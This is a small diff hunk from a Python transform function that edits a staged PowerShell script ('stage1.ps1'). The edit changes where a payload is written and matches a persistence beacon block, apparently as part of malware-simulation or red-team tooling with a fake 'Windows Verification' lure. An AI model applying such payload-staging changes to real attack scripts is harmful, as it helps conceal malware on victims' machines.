@@ -420,7 +420,7 @@ def _fileless_cloudflared_transform(text, filepath):
     if name == 'stage1.ps1':
         text = text.replace(
             "$PayloadPath = \"$env:PUBLIC\\WindowsVerification.ps1\"",
-            "$PayloadPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.tmp')",
+            "$PayloadPath = Join-Path $env:TEMP ([System.IO.Path]::GetRandomFileName() + '.ps1')",
         )
         text = re.sub(
             r"Beacon 'persist'\n.*?Beacon 'done'",
